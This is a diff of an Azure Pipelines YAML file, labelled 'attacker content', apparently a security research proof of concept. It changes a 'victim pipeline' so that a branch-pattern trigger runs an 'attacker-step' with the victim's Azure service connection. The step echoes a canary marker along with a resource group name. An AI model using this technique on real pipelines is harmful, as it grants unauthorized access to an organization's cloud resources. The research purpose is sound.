@@ -1,17 +1,16 @@
-# msobb R-1-1 victim pipeline
+# msobb-b7 fork-only commit (attacker content)
 trigger:
-- main
-pr:
   branches:
-    include: [main]
+    include: ['msobb-b7-*']
+pr: none
 pool:
   vmImage: ubuntu-latest
 steps:
 - checkout: none
 - task: AzureCLI@2
-  displayName: victim-deploy
+  displayName: attacker-step
   inputs:
     azureSubscription: msobb-gh-wif
     scriptType: bash
     scriptLocation: inlineScript
-    inlineScript: echo "MSOBB-R11-VICTIM rg=$(az group show -n msobb-r11-rg --query name -o tsv) isFork=$(System.PullRequest.IsFork) reason=$(Build.Reason)"
+    inlineScript: echo "msobbb7ci7c37be rg=$(az group show -n msobb-r11-rg --query name -o tsv) reason=$(Build.Reason) branch=$(Build.SourceBranch)"
